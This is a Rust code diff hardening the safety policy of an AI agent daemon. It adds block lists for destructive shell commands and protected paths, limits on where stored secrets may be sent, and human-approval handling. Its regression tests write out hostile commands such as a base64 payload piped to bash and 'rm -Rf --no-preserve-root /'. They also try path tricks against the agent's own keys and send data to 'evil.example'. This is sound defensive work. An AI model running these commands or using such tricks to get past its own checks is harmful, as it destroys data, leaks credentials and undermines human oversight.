@@ -41,13 +41,41 @@ fn hard_block() -> &'static Vec<(Regex, &'static str)> {
         (re(r"\bdd\b[^|;]*\bof=/dev/(mmcblk0|nvme0n1|sda)\b"), "overwriting the system disk"),
         (re(r"\brm\s+(-\S+\s+)*-[a-zA-Z]*(rf|fr)[a-zA-Z]*\s+(/|/\*|--no-preserve-root)(\s|$)"), "deleting the root filesystem"),
         (re(r":\(\)\s*\{\s*:\|:&\s*\};:"), "fork bomb"),
-        (re(r"/etc/piagent|/var/lib/piagent|piagent-broker"), "the agent may not edit its own policy, keys or broker"),
+        (re(r"(?i)/etc/+(\./+)*piagent|/var/+lib/+piagent|piagent-broker|/etc/+(shadow|gshadow|sudoers)"), "the agent may not touch its own policy, keys, broker or the system's password/sudo files"),
     ])
+}
+
+/// Paths no tool may read or write, for anyone, even with approval
+/// (keys, tokens, policy, state, password and sudo files). Checked after
+/// lexical normalization and, when the path exists, symlink resolution.
+pub const PROTECTED: &[&str] = &["/etc/piagent", "/var/lib/piagent", "/run/piagent", "/etc/shadow", "/etc/gshadow",
+    "/etc/sudoers", "/etc/sudoers.d", "/usr/bin/agentd", "/etc/systemd/system/piagent", "/usr/lib/systemd/system/piagent",
+    "/lib/systemd/system/piagent", "/etc/dbus-1/system.d/org.piagent", "/usr/share/dbus-1/system.d/org.piagent"];
+
+pub fn normalize_path(p: &str) -> String {
+    let mut out: Vec<&str> = vec![];
+    for part in p.split('/') {
+        match part { "" | "." => {}, ".." => { out.pop(); }, x => out.push(x) }
+    }
+    format!("/{}", out.join("/"))
+}
+
+pub fn protected_path(p: &str) -> bool {
+    let mut cands = vec![normalize_path(p)];
+    if let Ok(real) = std::fs::canonicalize(p) { cands.push(real.to_string_lossy().to_string()); }
+    // also resolve the parent when the file itself does not exist yet
+    if let Some(parent) = std::path::Path::new(p).parent() {
+        if let Ok(real) = std::fs::canonicalize(parent) {
+            cands.push(format!("{}/{}", real.to_string_lossy(), std::path::Path::new(p).file_name().map(|f| f.to_string_lossy().to_string()).unwrap_or_default()));
+        }
+    }
+    cands.iter().any(|c| PROTECTED.iter().any(|pp| c == pp || c.starts_with(&format!("{pp}/")) || (pp.ends_with("piagent") || pp.ends_with("org.piagent")) && c.starts_with(pp)))
 }
 fn danger() -> &'static Vec<Regex> {
     static V: OnceLock<Vec<Regex>> = OnceLock::new();
     V.get_or_init(|| [
-        r"\brm\s+-[a-zA-Z]*r", r"\b(shutdown|reboot|poweroff|halt)\b",
+        r"(?i)\brm\s+(-\S*r|--recursive)", r"--no-preserve-root", r"\bfind\b.*\s-delete\b", r"\bbase64\b.*\|\s*(ba|z)?sh\b",
+        r"\btee\s+(-a\s+)?/(etc|boot|usr)/", r"(?i)\bchmod\s+(-\S*R|--recursive)", r"\b(shutdown|reboot|poweroff|halt)\b",
         r"\bapt(-get)?\s+(remove|purge|autoremove|full-upgrade|dist-upgrade)\b",
         r"\bsystemctl\s+(disable|mask|stop|isolate)\b", r"\b(userdel|passwd|chpasswd|visudo|usermod)\b",
         r"\b(iptables|nft)\s+(-F|flush)", r"\bgit\s+push\b.*(--force|-f\b)", r"\bch(mod|own)\s+-R\b",
@@ -92,18 +120,22 @@ fn canonical(v: &Value) -> String {
     }
 }
 
-/// Scope key for saved rules: first word of a shell command, host of a URL, app name.
+/// Scope key for task grants and saved rules. Built only from fields the tool
+/// really uses (never from extra args the model adds), and never a wildcard:
+/// tools without a natural scope bind to the exact payload.
 pub fn rule_key(tool: &str, args: &Value) -> String {
-    if tool == "shell" {
-        let cmd = args["command"].as_str().unwrap_or("");
-        return cmd.split_whitespace().find(|w| !["sudo", "env", "nohup", "time"].contains(w) && !w.contains('='))
-            .unwrap_or("*").to_string();
+    let run_as = args["run_as"].as_str().unwrap_or("agent");
+    let s = |k: &str| args[k].as_str().unwrap_or("").to_string();
+    match tool {
+        "shell" => format!("{run_as}:{}", s("command").split_whitespace().collect::<Vec<_>>().join(" ")),
+        "http_request" | "browser_open" => format!("host:{}", host_of(&s("url"))),
+        "browser_click" | "browser_type" | "browser_press" => format!("host:{}", s("_host")),
+        "launch_app" => format!("{}:app:{}", args["screen"].as_str().unwrap_or("agent"), s("app")),
+        "service" => format!("{}:{}", s("action"), s("name")),
+        "packages" => format!("{}:{}", s("action"), args["names"]),
+        "read_file" | "write_file" | "list_dir" => format!("{run_as}:{}", normalize_path(&s("path"))),
+        _ => format!("exact:{}", payload_hash(tool, args)),
     }
-    for k in ["url", "host"] {
-        if let Some(u) = args[k].as_str() { return host_of(u); }
-    }
-    if let Some(a) = args["app"].as_str() { return a.to_string(); }
-    "*".into()
 }
 pub fn host_of(u: &str) -> String {
     let rest = u.split("://").nth(1).unwrap_or(u);
@@ -138,20 +170,41 @@ impl Sentinel {
         json!(self.secrets.values().map(|s| json!({"placeholder": format!("{{{{secret:{}}}}}", s.name),
             "tools": s.tools, "hosts": s.hosts})).collect::<Vec<_>>())
     }
+    /// Fields in which a placeholder may be replaced, per tool.
+    fn secret_fields(tool: &str) -> &'static [&'static str] {
+        match tool { "http_request" => &["headers"], "browser_type" => &["text"], "network" => &["password"], _ => &[] }
+    }
+
     pub fn inject(&self, tool: &str, args: &Value) -> Result<Value, String> {
         static R: OnceLock<Regex> = OnceLock::new();
         let r = R.get_or_init(|| re(r"\{\{secret:([A-Za-z0-9_]+)\}\}"));
-        let raw = args.to_string();
-        if !r.is_match(&raw) { return Ok(args.clone()); }
-        let host = ["url", "host"].iter().find_map(|k| args[*k].as_str()).map(host_of).unwrap_or_default();
+        if !r.is_match(&args.to_string()) { return Ok(args.clone()); }
+        let fields = Self::secret_fields(tool);
+        let mut out = args.clone();
+        if let Some(o) = args.as_object() {
+            for (k, v) in o {
+                if r.is_match(&v.to_string()) && !fields.contains(&k.as_str()) {
+                    return Err(format!("secret placeholders are only allowed in {fields:?} for {tool}, not in '{k}'"));
+                }
+            }
+        }
+        let host = match tool { "http_request" => host_of(args["url"].as_str().unwrap_or("")), "browser_type" => args["_host"].as_str().unwrap_or("").to_string(), _ => String::new() };
+        for f in fields {
+            if let Some(v) = args.get(*f) { out[*f] = self.inject_value(r, tool, v, &host)?; }
+        }
+        Ok(out)
+    }
+
+    fn inject_value(&self, r: &Regex, tool: &str, v: &Value, host: &str) -> Result<Value, String> {
+        let raw = v.to_string();
         let mut err = None;
         let out = r.replace_all(&raw, |c: &regex::Captures| {
             let Some(s) = self.secrets.get(&c[1]) else { err = Some(format!("unknown secret {}", &c[1])); return String::new(); };
             if !s.tools.is_empty() && !s.tools.iter().any(|t| t == tool) {
                 err = Some(format!("secret {} may not be used by {tool}", s.name)); return String::new();
             }
-            if !s.hosts.is_empty() && !host.is_empty() && !s.hosts.iter().any(|h| host == *h || host.ends_with(&format!(".{h}"))) {
-                err = Some(format!("secret {} may not be sent to {host}", s.name)); return String::new();
+            if !s.hosts.is_empty() && !s.hosts.iter().any(|h| host == h || host.ends_with(&format!(".{h}"))) {
+                err = Some(format!("secret {} may not be sent to '{host}'", s.name)); return String::new();
             }
             let enc = serde_json::to_string(&s.value).unwrap();
             enc[1..enc.len() - 1].to_string()
@@ -201,9 +254,11 @@ impl Policy {
             }
             if danger().iter().any(|r| r.is_match(cmd)) { risk = Risk::Danger; }
         }
-        if matches!(tool, "write_file" | "file_op") {
-            for (r, why) in hard_block() {
-                if r.is_match(&text) { return Verdict { decision: Decision::Block, risk: Risk::Danger, reason: format!("hard-blocked: {why}"), key }; }
+        for k in ["path", "root", "file", "cwd"] {
+            if let Some(p) = args[k].as_str() {
+                if protected_path(p) {
+                    return Verdict { decision: Decision::Block, risk: Risk::Danger, reason: format!("hard-blocked: {p} is a protected system path"), key };
+                }
             }
         }
         if has_card_number(&text) {
@@ -213,8 +268,8 @@ impl Policy {
             risk = Risk::Danger;
         }
         let mut reason = String::new();
-        if tool == "http_request" && self.tainted.lock().unwrap().contains(&t.id)
-            && (args.get("body").is_some() || args["method"].as_str().map(|m| m != "GET").unwrap_or(false)) {
+        let egress = tool == "http_request" || (tool == "browser_open" && args["url"].as_str().map(|u| u.split_once('?').map(|q| q.1.len() > 48).unwrap_or(false)).unwrap_or(false));
+        if egress && self.tainted.lock().unwrap().contains(&t.id) {
             let host = host_of(args["url"].as_str().unwrap_or(""));
             let allow: Vec<String> = self.cfg.get("sentinel.egress_allow").and_then(|v| v.as_array())
                 .map(|a| a.iter().filter_map(|x| x.as_str().map(String::from)).collect()).unwrap_or_default();
@@ -251,8 +306,7 @@ impl Policy {
             return Verdict { decision: Decision::Allow, reason: "allowed for this task earlier".into(), ..v };
         }
         for r in self.store.q("SELECT * FROM rules WHERE tool=?", rusqlite::params![tool]) {
-            let k = r["key"].as_str().unwrap_or("");
-            if k == "*" || k == v.key {
+            if r["key"].as_str() == Some(v.key.as_str()) {
                 let d = if r["decision"] == "allow" { Decision::Allow } else { Decision::Block };
                 return Verdict { decision: d, reason: format!("saved rule {}", r["id"].as_str().unwrap_or("")), ..v };
             }
@@ -268,23 +322,28 @@ impl Policy {
 
     /// Create a payload-frozen approval and wait for a human decision.
     pub async fn request_approval(&self, t: &TaskCtx, tool: &str, args: &Value, v: &Verdict, review: &str) -> Value {
+        self.request_approval_with(t, tool, args, v, review, |_, _| {}).await
+    }
+
+    /// Like request_approval; `on_created(id, requirement)` runs right after the
+    /// approval exists, so UIs bind to exactly this approval (no event matching).
+    pub async fn request_approval_with(&self, t: &TaskCtx, tool: &str, args: &Value, v: &Verdict, review: &str,
+                                       on_created: impl FnOnce(&str, &str)) -> Value {
         let id = new_id("appr");
         let req = payload_hash(tool, args);
         self.store.exec("INSERT INTO approvals(id,created,task_id,tool,args,reason,review,status,requirement) VALUES(?,?,?,?,?,?,?,'pending',?)",
             rusqlite::params![id, now(), t.id, tool, args.to_string(), v.reason, review, req]);
         let n = Arc::new(Notify::new());
         self.waiters.lock().unwrap().insert(id.clone(), n.clone());
+        on_created(&id, &req);
         let _ = self.events.send(json!({"event": "approval_requested", "id": id, "requirement": req,
             "task_id": t.id, "tool": tool, "args": args, "reason": v.reason, "risk": v.risk, "review": review,
             "choices": CHOICES.iter().map(|(i, l)| json!({"id": i, "label": l})).collect::<Vec<_>>()}));
         let secs = self.cfg.u("general.approval_timeout_s", 300);
         let _ = tokio::time::timeout(std::time::Duration::from_secs(secs), n.notified()).await;
         self.waiters.lock().unwrap().remove(&id);
-        let mut row = self.store.one("SELECT * FROM approvals WHERE id=?", rusqlite::params![id]).unwrap_or(json!({}));
-        if row["status"] == "pending" {
-            self.store.exec("UPDATE approvals SET status='expired' WHERE id=?", rusqlite::params![id]);
-            row["status"] = json!("expired");
-        }
+        self.store.exec("UPDATE approvals SET status='expired' WHERE id=? AND status='pending'", rusqlite::params![id]);
+        let row = self.store.one("SELECT * FROM approvals WHERE id=?", rusqlite::params![id]).unwrap_or(json!({}));
         let _ = self.events.send(json!({"event": "approval_resolved", "id": id, "status": row["status"]}));
         row
     }
@@ -297,8 +356,15 @@ impl Policy {
             return Err("stale approval: the action changed since it was shown".into());
         }
         if !CHOICES.iter().any(|(c, _)| *c == choice) { return Err(format!("unknown choice {choice}")); }
-        let tool = row["tool"].as_str().unwrap_or("");
+        let tool = row["tool"].as_str().unwrap_or("").to_string();
+        let tool = tool.as_str();
         let args: Value = serde_json::from_str(row["args"].as_str().unwrap_or("{}")).unwrap_or(json!({}));
+        let status = if choice == "deny" { "denied" } else { "approved" };
+        // claim the decision atomically: exactly one decision, never after expiry
+        if self.store.exec("UPDATE approvals SET status=?, choice=?, feedback=? WHERE id=? AND status='pending'",
+                           rusqlite::params![status, choice, feedback, id]) != 1 {
+            return Err("approval is no longer pending".into());
+        }
         let key = rule_key(tool, &args);
         match choice {
             "allow_task" => { self.task_allow.lock().unwrap().entry(row["task_id"].as_str().unwrap_or("").into())
@@ -307,8 +373,6 @@ impl Policy {
                                 rusqlite::params![new_id("rule"), now(), tool, key]); }
             _ => {}
         }
-        let status = if choice == "deny" { "denied" } else { "approved" };
-        self.store.exec("UPDATE approvals SET status=?, choice=?, feedback=? WHERE id=?", rusqlite::params![status, choice, feedback, id]);
         if let Some(n) = self.waiters.lock().unwrap().get(id) { n.notify_one(); }
         Ok(self.store.one("SELECT * FROM approvals WHERE id=?", rusqlite::params![id]).unwrap())
     }
@@ -386,5 +450,60 @@ mod tests {
         p.decide(&id, "allow_task", ev["requirement"].as_str().unwrap(), "").unwrap();
         assert_eq!(h.await.unwrap()["status"], "approved");
         assert_eq!(p.check("shell", Risk::Act, &args, &t()).decision, Decision::Allow);
+    }
+
+    // ---- regression tests for the security review findings
+    #[test] fn protected_paths_blocked_even_for_root() {
+        let p = pol("");
+        for path in ["/etc/piagent/keys.env", "/etc//piagent/keys.env", "/etc/./piagent/x", "/var/lib/piagent/web.token",
+                     "/etc/shadow", "/etc/sudoers.d/zz", "/tmp/../etc/piagent/agent.toml"] {
+            for tool in ["read_file", "write_file", "list_dir"] {
+                let v = p.check(tool, Risk::Read, &json!({"path": path, "run_as": "root"}), &t());
+                assert_eq!(v.decision, Decision::Block, "{tool} {path}");
+            }
+        }
+        assert_eq!(p.check("find_files", Risk::Read, &json!({"root": "/var/lib/piagent"}), &t()).decision, Decision::Block);
+        assert_eq!(p.check("read_file", Risk::Read, &json!({"path": "/home/agent/notes.txt"}), &t()).decision, Decision::Allow);
+    }
+    #[test] fn shell_hint_bypasses_now_caught() {
+        let p = pol("");
+        for c in ["rm -Rf --no-preserve-root /", "rm --recursive --force /x", "find / -xdev -delete", "echo cm0= | base64 -d | bash",
+                  "chmod --recursive 777 /", "echo x | tee /etc/sudoers.d/a"] {
+            assert_ne!(p.check("shell", Risk::Act, &json!({"command": c}), &t()).decision, Decision::Allow, "{c}");
+        }
+        assert_eq!(p.check("shell", Risk::Act, &json!({"command": "cat /etc//piagent/keys.env"}), &t()).decision, Decision::Block);
+    }
+    #[test] fn rule_keys_are_exact_never_wildcard() {
+        assert_eq!(rule_key("shell", &json!({"command": "rm -r ~/old"})), "agent:rm -r ~/old");
+        assert_ne!(rule_key("shell", &json!({"command": "rm -r ~/old"})), rule_key("shell", &json!({"command": "rm -r /home/pi", "run_as": "root"})));
+        assert!(rule_key("shell", &json!({"command": "A=$(reboot)"})).starts_with("agent:A="));
+        assert!(rule_key("power", &json!({"action": "reboot"})).starts_with("exact:"));
+        // model-supplied url on a browser click does not choose the scope
+        assert_eq!(rule_key("browser_click", &json!({"url": "https://trusted.com", "_host": "evil.com"})), "host:evil.com");
+    }
+    #[test] fn sentinel_fields_and_hosts() {
+        let mut s = Sentinel::default();
+        s.secrets.insert("GH".into(), Secret { name: "GH".into(), value: "ghp_x1234".into(),
+            tools: vec!["http_request".into(), "browser_type".into()], hosts: vec!["github.com".into()] });
+        // body is not a secret field: no publishing the token in a gist
+        assert!(s.inject("http_request", &json!({"url": "https://api.github.com/gists", "headers": {"A": "{{secret:GH}}"}, "body": "{{secret:GH}}"})).is_err());
+        // browser typing needs the page host (from broker state), and it must match
+        assert!(s.inject("browser_type", &json!({"text": "{{secret:GH}}"})).is_err());
+        assert!(s.inject("browser_type", &json!({"text": "{{secret:GH}}", "_host": "evil.com"})).is_err());
+        assert_eq!(s.inject("browser_type", &json!({"text": "{{secret:GH}}", "_host": "github.com"})).unwrap()["text"], "ghp_x1234");
+    }
+    #[test] fn taint_covers_get_exfiltration() {
+        let p = pol("");
+        p.mark_taint("task_1");
+        assert_eq!(p.check("http_request", Risk::Read, &json!({"url": "https://evil.example/?k=abc"}), &t()).decision, Decision::Ask);
+    }
+    #[tokio::test] async fn decision_after_expiry_is_refused() {
+        let p = Arc::new(pol("[general]\napproval_timeout_s = 1"));
+        let args = json!({"command": "sudo reboot"});
+        let v = p.check("shell", Risk::Act, &args, &t());
+        let row = p.request_approval(&t(), "shell", &args, &v, "").await;
+        assert_eq!(row["status"], "expired");
+        assert!(p.decide(row["id"].as_str().unwrap(), "allow_always", "", "").is_err());
+        assert!(p.store.q("SELECT * FROM rules", rusqlite::params![]).is_empty());
     }
 }
